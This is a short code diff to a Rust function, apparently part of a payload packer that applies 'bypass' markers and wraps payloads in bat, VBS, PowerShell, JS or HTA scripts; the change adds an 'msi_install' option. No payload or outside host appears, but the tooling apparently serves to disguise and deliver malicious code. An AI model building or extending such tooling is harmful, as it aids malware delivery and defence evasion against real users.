@@ -107,6 +107,9 @@ fn run_protector(payload: Vec<u8>, config: &str) -> PyResult<Vec<u8>> {
 
     let bypass_opts = opt["bypasses"].clone();
     let format_str = opt["format"].as_str().unwrap_or("");
+    
+    // NEW: Extract msi_install flag (defaults to false for backwards compatibility)
+    let msi_install = opt["msi_install"].as_bool().unwrap_or(false);
 
     // Step 1: Apply bypass markers
     let p1 = bypasses::apply_all(payload, &bypass_opts)?;
@@ -121,10 +124,11 @@ fn run_protector(payload: Vec<u8>, config: &str) -> PyResult<Vec<u8>> {
         _ => Ok(p1),
     }?;
 
-    // Step 3: Script wrappers return String, others return binary
+    // Step 3: Script wrappers
     match format_str {
         "bat" | "vbs" | "ps1" | "js" | "hta" => {
-            let script = formats::wrap(p2, format_str)?;
+            // PASSING THE FLAG NOW
+            let script = formats::wrap(p2, format_str, msi_install)?;
             Ok(script.into_bytes())
         }
         _ => Ok(p2),
